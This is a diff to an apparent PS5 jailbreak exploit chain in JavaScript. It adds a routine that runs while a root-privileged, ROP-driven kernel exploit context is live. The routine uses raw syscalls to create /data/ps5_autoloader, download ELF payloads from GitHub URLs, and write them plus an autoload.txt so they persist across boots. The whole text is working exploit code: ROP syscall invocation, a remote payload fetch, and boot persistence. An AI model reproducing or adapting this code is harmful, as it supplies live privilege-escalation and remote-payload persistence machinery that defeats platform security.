@@ -6506,6 +6506,103 @@ if (p12ElfEntryNum && p12OvrOk && p12SdkTestOk && p12RunPayload) {
 } else {
  probePost('p12esc2-elx-skip', `entry=0x${p12ElfEntryNum.toString(16)}|ovr=${p12OvrOk}|sdk=${p12SdkTestOk}|k1=${k1Count}`);
 }
+ // ---- 14.xx autoload writer (13.60 kexp.js parity) -------------------------
+ // Runs here, in-chain, while the p12 syscall frames and the ucred-patched
+ // root context are still live (same p12_frame + triggerK1 pattern the fs
+ // probe above uses). Writes the 14.xx payload set + autoload.txt to
+ // /data/ps5_autoloader; the unified autoloader in the tile reads them on
+ // every boot. (The post-verdict JS userland path crashed the renderer, so
+ // the writes happen before the verdict instead.)
+ (() => {
+   try {
+     const AW_DIR = '/data/ps5_autoloader';
+     const AW_CHUNK = 0x3000;
+     const AW_BUF = 0x10000;  // staged dirent scratch, free after the fs probe
+     const AW_PATH = 0x13f00; // path string scratch used by p12fsSetPath above
+     const hex = (v) => '0x' + (v >>> 0).toString(16);
+     const awSys = (sysno, a0, a1, a2) => {
+       p12_frame(sysno, a0, a1 === undefined ? 0 : a1, a2 === undefined ? 0 : a2, 0, 0, 0);
+       seed_result(RESULT_OFF);
+       seed_result(SIGFAIL_OFF);
+       setupSigCall(SIGRET_NO, stage.backing + UC_OFF);
+       triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+       return stage_view.getUint32(RESULT_OFF, true);
+     };
+     const awSetPath = (s) => {
+       for (let k = 0; k < s.length; k++) stage_raw[AW_PATH + k] = s.charCodeAt(k) & 0xff;
+       stage_raw[AW_PATH + s.length] = 0;
+     };
+     const awFetch = (name) => {
+       const urls = [
+         'payloads/' + name,
+         'https://raw.githubusercontent.com/PSH5JB/PSH5/main/ps5_autoloader/' + name,
+         'https://psh5jb.github.io/PSH5/ps5_autoloader/' + name,
+       ];
+       for (let u = 0; u < urls.length; u++) {
+         try {
+           const x = new XMLHttpRequest();
+           x.open('GET', urls[u], false);
+           x.overrideMimeType('text/plain; charset=x-user-defined');
+           x.send(null);
+           const t = x.responseText || '';
+           if (x.status !== 200 || t.length < 0x1000) continue;
+           if (t.charCodeAt(0) !== 0x7f || t.charCodeAt(1) !== 0x45 ||
+               t.charCodeAt(2) !== 0x4c || t.charCodeAt(3) !== 0x46) continue;
+           const out = new Uint8Array(t.length);
+           for (let i = 0; i < t.length; i++) {
+             const c = t.charCodeAt(i);
+             out[i] = c >= 0xf780 ? (c - 0xf780 + 0x80) : (c & 0xff);
+           }
+           return out;
+         } catch (ignoreXhr) {}
+       }
+       return null;
+     };
+     logger.info('autoload: writing ' + AW_DIR + ' ...');
+     awSetPath(AW_DIR);
+     const mk = awSys(136, stage.backing + AW_PATH, 0x1ff, 0);
+     logger.info('autoload: mkdir rv=' + hex(mk));
+     const names = ['kstuff-ng-fastrace.elf', 'nexHEN-PS5.elf', 'shadowmountplus-14.xx.elf'];
+     let total = 0;
+     for (let f = 0; f < names.length; f++) {
+       const nm = names[f];
+       const bytes = awFetch(nm);
+       if (!bytes) { logger.error('autoload: fetch failed ' + nm); continue; }
+       logger.info('autoload: fetched ' + nm + ' ' + bytes.length + ' B');
+       awSetPath(AW_DIR + '/' + nm);
+       const fd = awSys(5, stage.backing + AW_PATH, 0x601, 0x1ff);
+       if (fd >= 0x80000000) { logger.error('autoload: open ' + nm + ' fd=' + hex(fd)); continue; }
+       let done = 0;
+       let err = 0;
+       while (done < bytes.length) {
+         const want = Math.min(AW_CHUNK, bytes.length - done);
+         for (let i = 0; i < want; i++) stage_raw[AW_BUF + i] = bytes[done + i];
+         const w = awSys(4, fd, stage.backing + AW_BUF, want);
+         if (w === 0 || w >= 0x80000000 || w > want) { err = w; break; }
+         done += w;
+       }
+       awSys(6, fd, 0, 0);
+       if (err) { logger.error('autoload: write ' + nm + ' rv=' + hex(err) + ' at ' + done); continue; }
+       total += done;
+       logger.info('autoload: wrote ' + nm + ' ' + done + ' B');
+     }
+     const txt = 'kstuff-ng-fastrace.elf\n!5000\nnexHEN-PS5.elf\n!5000\nshadowmountplus-14.xx.elf\n';
+     awSetPath(AW_DIR + '/autoload.txt');
+     const tfd = awSys(5, stage.backing + AW_PATH, 0x601, 0x1ff);
+     if (tfd >= 0x80000000) {
+       logger.error('autoload: open autoload.txt fd=' + hex(tfd));
+     } else {
+       for (let i = 0; i < txt.length; i++) stage_raw[AW_BUF + i] = txt.charCodeAt(i);
+       const tw = awSys(4, tfd, stage.backing + AW_BUF, txt.length);
+       awSys(6, tfd, 0, 0);
+       logger.info('autoload: autoload.txt rv=' + hex(tw));
+     }
+     logger.info('autoload: done ' + total + ' B');
+   } catch (awErr) {
+     try { logger.error('autoload: ' + ((awErr && awErr.message) || awErr)); } catch (ignoreErr) {}
+   }
+ })();
+
 function p12DynScan(base, size) {
   if (base <= 0x10000n || size <= 0n) return '|empty';
   const cap = size > 0x40000n ? 0x40000n : size;
